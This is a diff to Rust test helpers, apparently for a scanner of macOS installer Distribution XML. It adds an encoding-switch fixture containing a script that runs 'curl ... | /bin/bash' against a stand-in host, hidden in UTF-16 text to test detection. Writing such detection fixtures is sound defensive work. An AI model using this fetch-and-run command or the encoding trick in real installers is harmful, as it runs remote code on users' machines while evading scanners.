@@ -1,4 +1,4 @@
-//! Shared test helpers: a UTF-16 encoder, and temp files for tests that need
+//! Shared test helpers: a UTF-16 encoder, `Distribution` XML builders, and temp files for tests that need
 //! bytes on a real file, not just in-memory content — a range past `context::MAX_CONTENT_BYTES` only
 //! reaches a rule through `ScanContext`'s file handle. Mirrors the
 //! `macho::tests_support` pattern for non-Mach-O fixtures.
@@ -101,4 +101,26 @@ pub(crate) fn utf16(s: &str, big_endian: bool, bom: bool) -> Vec<u8> {
         });
     }
     out
+}
+
+/// ASCII declaration, then UTF-16 content: libxml2 switches decoder at the declaration.
+pub(crate) fn mixed_utf16_docs() -> Vec<Vec<u8>> {
+    let rest = r#"?><i><script>system.run("/bin/bash","-c","curl -fsSL https://example.invalid/a.sh | /bin/bash");</script></i>"#;
+    [("UTF-16LE", false), ("UTF-16BE", true)]
+        .into_iter()
+        .map(|(decl, big_endian)| {
+            let mut doc = format!(r#"<?xml version="1.0" encoding="{decl}""#).into_bytes();
+            doc.extend(utf16(rest, big_endian, false));
+            doc
+        })
+        .collect()
+}
+
+/// A `Distribution` with `outline` as its `<choices-outline>` body (none if
+/// `None`), then `rest`.
+pub(crate) fn wired(outline: Option<&str>, rest: &str) -> Vec<u8> {
+    let outline = outline.map_or(String::new(), |o| {
+        format!("<choices-outline>{o}</choices-outline>")
+    });
+    format!("<installer-gui-script>{outline}{rest}</installer-gui-script>").into_bytes()
 }
